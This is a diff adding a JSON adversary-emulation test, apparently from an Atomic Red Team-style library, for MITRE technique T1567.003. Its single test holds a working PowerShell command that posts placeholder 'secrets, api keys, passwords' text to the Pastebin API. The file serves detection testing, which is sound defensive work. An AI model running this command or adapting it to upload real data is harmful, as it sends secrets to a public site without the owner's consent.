@@ -1,0 +1,13 @@
+{
+  "ID": "T1567.003",
+  "Title": "Exfiltration Over Web Service: Exfiltration to Text Storage Sites",
+  "Description": "This technique covers adversaries exfiltrating data by posting it to public text-paste storage websites over HTTP(S), abusing legitimate web services to disguise data theft.",
+  "atomic_tests": [
+    {
+      "title": "Exfiltrate data with HTTP POST to text storage sites - pastebin.com (Windows)",
+      "auto_generated_guid": "c2e8ab6e-431e-460a-a2aa-3bc6a32022e3",
+      "description": "Uses an HTTP POST via the Pastebin API to upload simulated sensitive content as a new paste.",
+      "command": "$apiKey = \"#{api_key}\"\n$content = \"secrets, api keys, passwords...\"\n$url = \"https://pastebin.com/api/api_post.php\"\n$postData = @{\n  api_dev_key   = $apiKey\n  api_option    = \"paste\"\n  api_paste_code = $content\n}\n$response = Invoke-RestMethod -Uri $url -Method Post -Body $postData\nWrite-Host \"Your paste URL: $response\"\n"
+    }
+  ]
+}
